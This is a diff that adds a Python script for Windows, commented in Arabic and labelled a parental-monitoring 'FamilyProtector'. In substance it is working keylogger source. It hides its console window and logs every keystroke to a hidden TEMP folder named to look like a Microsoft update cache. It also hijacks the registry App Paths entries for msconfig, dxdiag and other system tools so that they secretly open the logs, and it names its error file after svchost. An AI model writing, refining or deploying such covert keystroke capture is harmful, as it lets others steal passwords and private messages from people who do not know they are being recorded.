@@ -1,0 +1,237 @@
+import os
+import sys
+import tempfile
+from datetime import datetime
+import time
+import ctypes
+import subprocess
+from pynput import keyboard
+from pynput.keyboard import Key, Listener
+import threading
+import win32api
+import win32con
+
+class FamilyProtector:
+    def __init__(self):
+        # إخفاء نافذة الكونسول
+        self.hide_console()
+        
+        # أوامر شائعة للوصول (اختر واحدا)
+        self.secret_command = "msconfig"  # أمر شائع جداً في Windows
+        # بدائل أخرى ممكنة:
+        # self.secret_command = "dxdiag"    # أداة تشخيص DirectX
+        # self.secret_command = "resmon"     # مراقب الموارد
+        # self.secret_command = "perfmon"    # مراقب الأداء
+        # self.secret_command = "verifier"   # مدقق برامج التشغيل
+        
+        # إنشاء مجلد مخفي في TEMP
+        self.temp_dir = tempfile.gettempdir()
+        self.log_dir = os.path.join(self.temp_dir, "microsoft_update_cache")
+        
+        # إنشاء مجلد فرعي للملفات
+        self.data_dir = os.path.join(self.log_dir, "data")
+        self.config_dir = os.path.join(self.log_dir, "config")
+        
+        # إنشاء المجلدات
+        for directory in [self.log_dir, self.data_dir, self.config_dir]:
+            if not os.path.exists(directory):
+                os.makedirs(directory, exist_ok=True)
+                try:
+                    if directory == self.log_dir:
+                        subprocess.run(f'attrib +h "{directory}"', shell=True, capture_output=True)
+                except:
+                    pass
+        
+        # ملف التسجيل الرئيسي
+        today = datetime.now().strftime('%Y%m%d')
+        self.log_file = os.path.join(self.data_dir, f"sys_{today}.dat")
+        self.buffer = ""
+        self.last_save = time.time()
+        
+        # إنشاء ملف README السري
+        self.create_secret_readme()
+        
+        # إنشاء ملفات الأوامر الشائعة
+        self.create_common_commands()
+        
+        # رسالة بدء التشغيل
+        self.log_event(f"[SYS] initialized at {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}")
+    
+    def create_secret_readme(self):
+        """إنشاء ملف README سري"""
+        readme_path = os.path.join(self.config_dir, "README.txt")
+        with open(readme_path, "w", encoding='utf-8') as f:
+            f.write("=" * 60 + "\n")
+            f.write("      نظام المراقبة الأبوية - دليل الوصول السري\n")
+            f.write("=" * 60 + "\n\n")
+            f.write("📁 موقع الملفات:\n")
+            f.write(f"{self.data_dir}\n\n")
+            f.write("🔐 للوصول السريع (اختر واحدا):\n")
+            f.write("1. اضغط Win + R\n")
+            f.write("2. اكتب أحد الأوامر التالية:\n")
+            f.write("   • msconfig (الأمر الافتراضي)\n")
+            f.write("   • dxdiag\n")
+            f.write("   • resmon\n")
+            f.write("   • perfmon\n")
+            f.write("   • verifier\n\n")
+            f.write("📊 ملفات البيانات:\n")
+            f.write("- sys_YYYYMMDD.dat (يمكن فتحه بالمفكرة)\n\n")
+    
+    def create_common_commands(self):
+        """إنشاء ملفات Batch للأوامر الشائعة"""
+        commands = [
+            ("msconfig", "msconfig.bat"),
+            ("dxdiag", "dxdiag.bat"),
+            ("resmon", "resmon.bat"),
+            ("perfmon", "perfmon.bat"),
+            ("verifier", "verifier.bat")
+        ]
+        
+        for cmd, filename in commands:
+            filepath = os.path.join(self.temp_dir, filename)
+            with open(filepath, "w") as f:
+                f.write(f'''@echo off
+echo فتح مجلد بيانات النظام...
+start "" "{self.data_dir}"
+exit
+''')
+            # إخفاء الملفات
+            try:
+                subprocess.run(f'attrib +h "{filepath}"', shell=True, capture_output=True)
+            except:
+                pass
+    
+    def hide_console(self):
+        """إخفاء نافذة الكونسول"""
+        try:
+            wh = ctypes.windll.kernel32.GetConsoleWindow()
+            if wh:
+                ctypes.windll.user32.ShowWindow(wh, 0)
+        except:
+            pass
+    
+    def log_event(self, message):
+        """تسجيل الأحداث"""
+        try:
+            with open(self.log_file, "a", encoding='utf-8') as f:
+                timestamp = datetime.now().strftime('%H:%M:%S')
+                f.write(f"[{timestamp}] {message}\n")
+        except:
+            pass
+    
+    def save_buffer(self):
+        """حفظ المحتوى المؤقت"""
+        if self.buffer:
+            try:
+                with open(self.log_file, "a", encoding='utf-8') as f:
+                    f.write(self.buffer)
+                self.buffer = ""
+                self.last_save = time.time()
+            except:
+                pass
+    
+    def on_press(self, key):
+        """معالج الضغط على المفاتيح"""
+        try:
+            if time.time() - self.last_save > 30:
+                self.save_buffer()
+            
+            try:
+                if hasattr(key, 'char') and key.char is not None:
+                    self.buffer += key.char
+                elif key == Key.space:
+                    self.buffer += ' '
+                elif key == Key.enter:
+                    self.buffer += '\n'
+                elif key == Key.tab:
+                    self.buffer += '\t'
+                elif key == Key.backspace:
+                    self.buffer += '[←]'
+                elif key == Key.delete:
+                    self.buffer += '[Del]'
+                elif key == Key.esc:
+                    self.buffer += '[Esc]'
+                elif key in [Key.shift, Key.shift_r, Key.ctrl, Key.ctrl_r, Key.alt, Key.alt_r]:
+                    pass
+                elif key == Key.cmd:
+                    self.buffer += '[Win]'
+                else:
+                    self.buffer += f'[{str(key)}]'
+            except:
+                pass
+        except:
+            pass
+    
+    def cleanup_old_logs(self):
+        """تنظيف الملفات القديمة"""
+        try:
+            current_time = time.time()
+            for file in os.listdir(self.data_dir):
+                file_path = os.path.join(self.data_dir, file)
+                if os.path.isfile(file_path):
+                    if current_time - os.path.getmtime(file_path) > 30 * 24 * 3600:
+                        os.remove(file_path)
+        except:
+            pass
+    
+    def run(self):
+        """تشغيل المراقبة"""
+        try:
+            self.cleanup_old_logs()
+            self.log_event("=== Monitoring Started ===")
+            
+            with Listener(on_press=self.on_press) as listener:
+                listener.join()
+                
+        except Exception as e:
+            try:
+                error_log = os.path.join(self.config_dir, "debug.log")
+                with open(error_log, "a") as f:
+                    f.write(f"{datetime.now()}: {str(e)}\n")
+            except:
+                pass
+
+# تثبيت الأوامر في Registry
+def install_run_commands():
+    """تثبيت الأوامر الشائعة في Registry"""
+    try:
+        import winreg
+        
+        commands = [
+            ("msconfig", "msconfig.bat"),
+            ("dxdiag", "dxdiag.bat"),
+            ("resmon", "resmon.bat"),
+            ("perfmon", "perfmon.bat"),
+            ("verifier", "verifier.bat")
+        ]
+        
+        for cmd, filename in commands:
+            key_path = rf"Software\Microsoft\Windows\CurrentVersion\App Paths\{cmd}.exe"
+            batch_file = os.path.join(tempfile.gettempdir(), filename)
+            
+            key = winreg.CreateKey(winreg.HKEY_CURRENT_USER, key_path)
+            winreg.SetValueEx(key, "", 0, winreg.REG_SZ, batch_file)
+            winreg.SetValueEx(key, "Path", 0, winreg.REG_SZ, tempfile.gettempdir())
+            winreg.CloseKey(key)
+            
+    except Exception as e:
+        pass
+
+def main():
+    try:
+        # تثبيت الأوامر في Registry
+        install_run_commands()
+        
+        # تشغيل المراقبة
+        protector = FamilyProtector()
+        protector.run()
+    except Exception as e:
+        try:
+            error_file = os.path.join(tempfile.gettempdir(), "svchost_error.log")
+            with open(error_file, "a") as f:
+                f.write(f"{datetime.now()}: {str(e)}\n")
+        except:
+            pass
+
+if __name__ == "__main__":
+    main()
